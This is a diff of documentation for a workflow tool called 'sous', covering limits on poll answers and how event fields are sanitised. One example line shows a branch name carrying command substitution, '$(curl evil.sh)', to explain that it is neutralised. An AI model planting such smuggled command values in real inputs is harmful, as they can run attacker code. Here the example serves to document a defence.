@@ -92,7 +92,8 @@ A source is a file named `<name>.mjs`, `.js`, `.py` or `.sh`. sous looks for it 
   `wait`, in seconds and up to an hour, is how long the outside system asks it to wait, such as
   after a rate limit. sous does not poll that trigger again before then.
 - An answer larger than 64 MB is a failed call. So is a poll answer whose `cursor` is null,
-  `false`, `0` or empty text, and an answer file that is a pipe or a device rather than a file.
+  `false`, `0` or empty text, an answer that nests deeper than 64 levels, and an answer file that
+  is a pipe or a device rather than a file.
 
 A request:
 
@@ -233,8 +234,9 @@ sous builds `args.event` from the source's event with these checks.
 - `item` holds numbers, booleans, and strings of the same character set up to 200 characters, or
   lists of those. sous replaces every other character, and a leading `-` or `+`, with `_`. A branch named
   `$(curl evil.sh)` reaches the workflow as `__curl_evil.sh_`.
-- `text` holds strings. sous removes control characters and the characters a reader cannot see:
-  zero-width ones, direction marks and overrides, Unicode tag characters and variation selectors.
+- `text` holds strings. sous removes control characters and every character Unicode shows as
+  nothing, such as zero-width ones, direction marks and overrides, tag characters and variation
+  selectors. Line breaks and tabs stay.
   It hides credentials of a known shape with `redactKnownCredentials`, such as a private key, a
   Bearer header, a token that starts with `ghp_` or `eyJ`, and a value after `token=`. Version
   numbers, file names, domains and commit hashes stay. Then it cuts each to 20,000 characters, so
